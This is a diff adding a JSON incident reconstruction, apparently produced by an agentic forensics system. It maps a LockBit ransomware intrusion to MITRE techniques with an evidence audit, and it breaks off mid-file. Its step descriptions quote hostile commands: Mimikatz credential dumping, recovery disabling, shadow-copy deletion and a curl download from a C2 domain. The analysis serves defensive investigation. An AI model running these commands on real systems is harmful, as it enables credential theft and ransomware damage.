@@ -1,0 +1,3087 @@
+{
+  "incident_summary": "Attacker compromised vnevado-win10v, used Mimikatz to steal credentials, performed Pass-the-Hash to vnevado-jumpv, and used PsExec for initial lateral movement. The attacker then moved laterally to multiple hosts (vnevado-win10s, win10r, win11t, win11u) using WMI, disabling recovery options, deleting shadow copies, and downloading payloads from a C2 server. Finally, LockBit ransomware was deployed on vnevado-win11u and vnevado-win11t.",
+  "attack_chain": [
+    {
+      "step_id": "S1",
+      "order": 1,
+      "attack_step": "Execute unknown malware on vnevado-win10v",
+      "step_description": "Active unknown malware was detected on vnevado-win10v, indicating initial compromise or payload execution.",
+      "tactic": "Execution",
+      "technique_id": "T1204",
+      "technique_name": "User Execution",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10v"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z"
+        ]
+      },
+      "supporting_evidence": [
+        "E0120"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S2",
+      "order": 2,
+      "attack_step": "Dump credentials using Mimikatz on vnevado-win10v",
+      "step_description": "Mimikatz was executed with 'sekurlsa::logonpasswords' to dump credentials from LSASS memory on vnevado-win10v.",
+      "tactic": "Credential Access",
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "entities": {
+        "files": [
+          "mimikatz.exe"
+        ],
+        "processes": [
+          "mimikatz.exe"
+        ],
+        "hosts": [
+          "vnevado-win10v"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z"
+        ]
+      },
+      "supporting_evidence": [
+        "E0130",
+        "E0140"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S3",
+      "order": 3,
+      "attack_step": "Perform Pass-the-Hash attack to vnevado-jumpv",
+      "step_description": "Mimikatz was used to perform a Pass-the-Hash (PTH) attack against user 'fk8mq' on the remote host vnevado-jumpv using a stolen NTLM hash.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1550.002",
+      "technique_name": "Use Alternate Authentication Material: Pass the Hash",
+      "entities": {
+        "files": [
+          "mimikatz.exe"
+        ],
+        "processes": [
+          "mimikatz.exe"
+        ],
+        "hosts": [
+          "vnevado-win10v",
+          "vnevado-jumpv"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z",
+          "fk8mq"
+        ]
+      },
+      "supporting_evidence": [
+        "E0144",
+        "E0157",
+        "E0162",
+        "E0180",
+        "E0188",
+        "E0196",
+        "E0199"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S4",
+      "order": 4,
+      "attack_step": "Launch remote command via PsExec",
+      "step_description": "PsExec was used to launch a command on a remote device, facilitating lateral movement from vnevado-win10v.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1021.002",
+      "technique_name": "Remote Services: SMB/Windows Admin Shares",
+      "entities": {
+        "files": [],
+        "processes": [
+          "cmd.exe",
+          "notepad.exe"
+        ],
+        "hosts": [
+          "vnevado-win10v"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z"
+        ]
+      },
+      "supporting_evidence": [
+        "E0212"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S5",
+      "order": 5,
+      "attack_step": "Lateral movement via WMI to vnevado-win10s",
+      "step_description": "Suspicious WMI process creation was observed on vnevado-win10s, indicating lateral movement and command execution via WMI.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1047",
+      "technique_name": "Windows Management Instrumentation",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10s"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0228",
+        "E0258"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S6",
+      "order": 6,
+      "attack_step": "Disable recovery on vnevado-win10s",
+      "step_description": "The command 'bcdedit /set recoveryenabled no' was executed on vnevado-win10s to disable system recovery options.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "bcdedit"
+        ],
+        "hosts": [
+          "vnevado-win10s"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0228"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S7",
+      "order": 7,
+      "attack_step": "Delete shadow copies on vnevado-win10s",
+      "step_description": "The command 'vssblatemp.exe delete shadows /all' was executed on vnevado-win10s to delete volume shadow copies.",
+      "tactic": "Impact",
+      "technique_id": "T1490.002",
+      "technique_name": "Inhibit System Recovery: Disable Recovery or Emergency Mode",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssblatemp.exe"
+        ],
+        "hosts": [
+          "vnevado-win10s"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0228"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S8",
+      "order": 8,
+      "attack_step": "Download payload from C2 on vnevado-win10s",
+      "step_description": "The command 'curl http://vectorsandarrows.com' was executed on vnevado-win10s to download additional payload or ransomware components.",
+      "tactic": "Command and Control",
+      "technique_id": "T1071.001",
+      "technique_name": "Application Layer Protocol: Web Protocols",
+      "entities": {
+        "files": [],
+        "processes": [
+          "curl"
+        ],
+        "hosts": [
+          "vnevado-win10s"
+        ],
+        "urls": [
+          "http://vectorsandarrows.com"
+        ],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0228",
+        "E0289"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S9",
+      "order": 9,
+      "attack_step": "Lateral movement via WMI to vnevado-win10r",
+      "step_description": "Suspicious WMI process creation was observed on vnevado-win10r, indicating lateral movement and command execution via WMI.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1047",
+      "technique_name": "Windows Management Instrumentation",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10r"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0235",
+        "E0267"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S10",
+      "order": 10,
+      "attack_step": "Disable recovery on vnevado-win10r",
+      "step_description": "The command 'bcdedit /set recoveryenabled no' was executed on vnevado-win10r to disable system recovery options.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "bcdedit"
+        ],
+        "hosts": [
+          "vnevado-win10r"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0235"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S11",
+      "order": 11,
+      "attack_step": "Delete shadow copies on vnevado-win10r",
+      "step_description": "The command 'vssblatemp.exe delete shadows /all' was executed on vnevado-win10r to delete volume shadow copies.",
+      "tactic": "Impact",
+      "technique_id": "T1490.002",
+      "technique_name": "Inhibit System Recovery: Disable Recovery or Emergency Mode",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssblatemp.exe"
+        ],
+        "hosts": [
+          "vnevado-win10r"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0235"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S12",
+      "order": 12,
+      "attack_step": "Download payload from C2 on vnevado-win10r",
+      "step_description": "The command 'curl http://vectorsandarrows.com' was executed on vnevado-win10r to download additional payload or ransomware components.",
+      "tactic": "Command and Control",
+      "technique_id": "T1071.001",
+      "technique_name": "Application Layer Protocol: Web Protocols",
+      "entities": {
+        "files": [],
+        "processes": [
+          "curl"
+        ],
+        "hosts": [
+          "vnevado-win10r"
+        ],
+        "urls": [
+          "http://vectorsandarrows.com"
+        ],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0235",
+        "E0299"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S13",
+      "order": 13,
+      "attack_step": "Lateral movement via WMI to vnevado-win11t",
+      "step_description": "Suspicious WMI process creation was observed on vnevado-win11t, indicating lateral movement and command execution via WMI.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1047",
+      "technique_name": "Windows Management Instrumentation",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win11t"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0318",
+        "E0335"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S14",
+      "order": 14,
+      "attack_step": "Disable recovery on vnevado-win11t",
+      "step_description": "The command 'bcdedit /set recoveryenabled no' was executed on vnevado-win11t to disable system recovery options.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "bcdedit"
+        ],
+        "hosts": [
+          "vnevado-win11t"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0318"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S15",
+      "order": 15,
+      "attack_step": "Delete shadow copies on vnevado-win11t",
+      "step_description": "The command 'vssblatemp.exe delete shadows /all' was executed on vnevado-win11t to delete volume shadow copies.",
+      "tactic": "Impact",
+      "technique_id": "T1490.002",
+      "technique_name": "Inhibit System Recovery: Disable Recovery or Emergency Mode",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssblatemp.exe"
+        ],
+        "hosts": [
+          "vnevado-win11t"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0318"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S16",
+      "order": 16,
+      "attack_step": "Download payload from C2 on vnevado-win11t",
+      "step_description": "The command 'curl http://vectorsandarrows.com' was executed on vnevado-win11t to download additional payload or ransomware components.",
+      "tactic": "Command and Control",
+      "technique_id": "T1071.001",
+      "technique_name": "Application Layer Protocol: Web Protocols",
+      "entities": {
+        "files": [],
+        "processes": [
+          "curl"
+        ],
+        "hosts": [
+          "vnevado-win11t"
+        ],
+        "urls": [
+          "http://vectorsandarrows.com"
+        ],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0318",
+        "E0351"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S17",
+      "order": 17,
+      "attack_step": "Lateral movement via WMI to vnevado-win11u",
+      "step_description": "Suspicious WMI process creation was observed on vnevado-win11u, indicating lateral movement and command execution via WMI.",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1047",
+      "technique_name": "Windows Management Instrumentation",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win11u"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0370",
+        "E0389",
+        "E0367"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S18",
+      "order": 18,
+      "attack_step": "Disable recovery on vnevado-win11u",
+      "step_description": "The command 'bcdedit /set recoveryenabled no' was executed on vnevado-win11u to disable system recovery options.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "bcdedit"
+        ],
+        "hosts": [
+          "vnevado-win11u"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0370"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S19",
+      "order": 19,
+      "attack_step": "Delete shadow copies on vnevado-win11u",
+      "step_description": "The command 'vssblatemp.exe delete shadows /all' was executed on vnevado-win11u to delete volume shadow copies.",
+      "tactic": "Impact",
+      "technique_id": "T1490.002",
+      "technique_name": "Inhibit System Recovery: Disable Recovery or Emergency Mode",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssblatemp.exe"
+        ],
+        "hosts": [
+          "vnevado-win11u"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0370"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S20",
+      "order": 20,
+      "attack_step": "Download payload from C2 on vnevado-win11u",
+      "step_description": "The command 'curl http://vectorsandarrows.com' was executed on vnevado-win11u to download additional payload or ransomware components.",
+      "tactic": "Command and Control",
+      "technique_id": "T1071.001",
+      "technique_name": "Application Layer Protocol: Web Protocols",
+      "entities": {
+        "files": [],
+        "processes": [
+          "curl"
+        ],
+        "hosts": [
+          "vnevado-win11u"
+        ],
+        "urls": [
+          "http://vectorsandarrows.com"
+        ],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0370",
+        "E0405"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S21",
+      "order": 21,
+      "attack_step": "Deploy LockBit ransomware on vnevado-win11u",
+      "step_description": "Ransomware-like behavior and GenRansom detection were observed on vnevado-win11u, indicating LockBit deployment.",
+      "tactic": "Impact",
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "entities": {
+        "files": [
+          "kiters.7z",
+          "kiters.7z.lockbit"
+        ],
+        "processes": [],
+        "hosts": [
+          "vnevado-win11u"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0221",
+        "E0223",
+        "E0406"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S22",
+      "order": 22,
+      "attack_step": "Deploy LockBit ransomware on vnevado-win11t",
+      "step_description": "Ransomware-like behavior and GenRansom detection were observed on vnevado-win11t, indicating LockBit deployment.",
+      "tactic": "Impact",
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "entities": {
+        "files": [
+          "characterical.zip"
+        ],
+        "processes": [],
+        "hosts": [
+          "vnevado-win11t"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0217",
+        "E0219",
+        "E0425"
+      ],
+      "confidence": "high"
+    }
+  ],
+  "causal_edges": [
+    {
+      "source": "S1",
+      "target": "S2",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0120",
+        "E0130"
+      ]
+    },
+    {
+      "source": "S2",
+      "target": "S3",
+      "relation": "enables",
+      "supporting_evidence": [
+        "E0130",
+        "E0144"
+      ]
+    },
+    {
+      "source": "S3",
+      "target": "S4",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0144",
+        "E0212"
+      ]
+    },
+    {
+      "source": "S4",
+      "target": "S5",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0212",
+        "E0228"
+      ]
+    },
+    {
+      "source": "S5",
+      "target": "S6",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0228"
+      ]
+    },
+    {
+      "source": "S6",
+      "target": "S7",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0228"
+      ]
+    },
+    {
+      "source": "S7",
+      "target": "S8",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0228"
+      ]
+    },
+    {
+      "source": "S8",
+      "target": "S9",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0228",
+        "E0235"
+      ]
+    },
+    {
+      "source": "S9",
+      "target": "S10",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0235"
+      ]
+    },
+    {
+      "source": "S10",
+      "target": "S11",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0235"
+      ]
+    },
+    {
+      "source": "S11",
+      "target": "S12",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0235"
+      ]
+    },
+    {
+      "source": "S12",
+      "target": "S13",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0235",
+        "E0318"
+      ]
+    },
+    {
+      "source": "S13",
+      "target": "S14",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0318"
+      ]
+    },
+    {
+      "source": "S14",
+      "target": "S15",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0318"
+      ]
+    },
+    {
+      "source": "S15",
+      "target": "S16",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0318"
+      ]
+    },
+    {
+      "source": "S16",
+      "target": "S17",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0318",
+        "E0370"
+      ]
+    },
+    {
+      "source": "S17",
+      "target": "S18",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0370"
+      ]
+    },
+    {
+      "source": "S18",
+      "target": "S19",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0370"
+      ]
+    },
+    {
+      "source": "S19",
+      "target": "S20",
+      "relation": "same_session_sequence",
+      "supporting_evidence": [
+        "E0370"
+      ]
+    },
+    {
+      "source": "S20",
+      "target": "S21",
+      "relation": "enables",
+      "supporting_evidence": [
+        "E0370",
+        "E0221"
+      ]
+    },
+    {
+      "source": "S21",
+      "target": "S22",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0221",
+        "E0217"
+      ]
+    }
+  ],
+  "metadata": {
+    "system": "AGENTIC_ECRAG",
+    "agentic": true,
+    "controller_version": "agentic_reconstruction_v3",
+    "working_memory_mode": "structured_attack_chain",
+    "memory_compression": "on",
+    "memory_token_budget": 12000,
+    "memory_budget_note": {
+      "enabled": true,
+      "memory_compression": "on",
+      "memory_token_budget": 12000,
+      "approx_tokens_used": 9400,
+      "raw_observation_tokens_estimate": 20413,
+      "dedup_savings_tokens_estimate": 11013,
+      "clipped_observation_count": 4,
+      "query_history_count": 4,
+      "unique_evidence_count": 32,
+      "full_card_count": 32,
+      "summarized_card_count": 0,
+      "omitted_card_count": 0
+    },
+    "oracle_mode": "none",
+    "agent_method": "reflection",
+    "action_mode": "typed",
+    "investigation_memory": true,
+    "support_audit": true,
+    "support_audit_note": {
+      "observed_evidence_count": 32,
+      "chain_status": "has_chain",
+      "missing_chain_with_observed_evidence": false,
+      "cited_observed_evidence_count": 30,
+      "unused_observed_evidence_count": 2,
+      "steps": [
+        {
+          "step_id": "S1",
+          "order": 1,
+          "claim": "Execute unknown malware on vnevado-win10v",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0120"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S2",
+          "order": 2,
+          "claim": "Dump credentials using Mimikatz on vnevado-win10v",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0130",
+            "E0140"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S3",
+          "order": 3,
+          "claim": "Perform Pass-the-Hash attack to vnevado-jumpv",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0144",
+            "E0157",
+            "E0162",
+            "E0180",
+            "E0188",
+            "E0196",
+            "E0199"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S4",
+          "order": 4,
+          "claim": "Launch remote command via PsExec",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0212"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S5",
+          "order": 5,
+          "claim": "Lateral movement via WMI to vnevado-win10s",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228",
+            "E0258"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S6",
+          "order": 6,
+          "claim": "Disable recovery on vnevado-win10s",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S7",
+          "order": 7,
+          "claim": "Delete shadow copies on vnevado-win10s",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S8",
+          "order": 8,
+          "claim": "Download payload from C2 on vnevado-win10s",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228",
+            "E0289"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S9",
+          "order": 9,
+          "claim": "Lateral movement via WMI to vnevado-win10r",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235",
+            "E0267"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S10",
+          "order": 10,
+          "claim": "Disable recovery on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S11",
+          "order": 11,
+          "claim": "Delete shadow copies on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S12",
+          "order": 12,
+          "claim": "Download payload from C2 on vnevado-win10r",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235",
+            "E0299"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S13",
+          "order": 13,
+          "claim": "Lateral movement via WMI to vnevado-win11t",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318",
+            "E0335"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S14",
+          "order": 14,
+          "claim": "Disable recovery on vnevado-win11t",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S15",
+          "order": 15,
+          "claim": "Delete shadow copies on vnevado-win11t",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S16",
+          "order": 16,
+          "claim": "Download payload from C2 on vnevado-win11t",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318",
+            "E0351"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S17",
+          "order": 17,
+          "claim": "Lateral movement via WMI to vnevado-win11u",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370",
+            "E0389",
+            "E0367"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S18",
+          "order": 18,
+          "claim": "Disable recovery on vnevado-win11u",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S19",
+          "order": 19,
+          "claim": "Delete shadow copies on vnevado-win11u",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S20",
+          "order": 20,
+          "claim": "Download payload from C2 on vnevado-win11u",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370",
+            "E0405"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S21",
+          "order": 21,
+          "claim": "Deploy LockBit ransomware on vnevado-win11u",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0221",
+            "E0223",
+            "E0406"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S22",
+          "order": 22,
+          "claim": "Deploy LockBit ransomware on vnevado-win11t",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0217",
+            "E0219",
+            "E0425"
+          ],
+          "unobserved_evidence": []
+        }
+      ],
+      "edges": [
+        {
+          "source": "S1",
+          "target": "S2",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0120",
+            "E0130"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S2",
+          "target": "S3",
+          "relation": "enables",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0130",
+            "E0144"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S3",
+          "target": "S4",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0144",
+            "E0212"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S4",
+          "target": "S5",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0212",
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S5",
+          "target": "S6",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S6",
+          "target": "S7",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S7",
+          "target": "S8",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S8",
+          "target": "S9",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0228",
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S9",
+          "target": "S10",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S10",
+          "target": "S11",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S11",
+          "target": "S12",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S12",
+          "target": "S13",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0235",
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S13",
+          "target": "S14",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S14",
+          "target": "S15",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S15",
+          "target": "S16",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S16",
+          "target": "S17",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0318",
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S17",
+          "target": "S18",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S18",
+          "target": "S19",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S19",
+          "target": "S20",
+          "relation": "same_session_sequence",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S20",
+          "target": "S21",
+          "relation": "enables",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0370",
+            "E0221"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S21",
+          "target": "S22",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0221",
+            "E0217"
+          ],
+          "unobserved_evidence": []
+        }
+      ],
+      "unsupported_step_count": 0
+    },
+    "investigation_memory_note": {
+      "entity_memory": {
+        "hosts": [],
+        "accounts": [
+          {
+            "value": "user",
+            "evidence_ids": [
+              "E0221",
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0217",
+              "E0223"
+            ],
+            "count": 14
+          }
+        ],
+        "files": [],
+        "processes": [],
+        "urls": [],
+        "ips": [
+          {
+            "value": "107.224.99.179",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0140",
+              "E0120",
+              "E0144"
+            ],
+            "count": 11
+          },
+          {
+            "value": "99.83.111.100",
+            "evidence_ids": [
+              "E0221",
+              "E0217",
+              "E0223",
+              "E0219",
+              "E0431",
+              "E0367"
+            ],
+            "count": 6
+          },
+          {
+            "value": "198.43.121.209",
+            "evidence_ids": [
+              "E0389",
+              "E0267",
+              "E0258",
+              "E0335"
+            ],
+            "count": 4
+          }
+        ],
+        "ports": [],
+        "paths": [
+          {
+            "value": "//vectorsandarrows.com",
+            "evidence_ids": [
+              "E0289",
+              "E0370",
+              "E0299",
+              "E0228",
+              "E0318",
+              "E0351",
+              "E0235",
+              "E0352"
+            ],
+            "count": 10
+          },
+          {
+            "value": "/domain",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/ntlm",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/run",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/user",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/all",
+            "evidence_ids": [
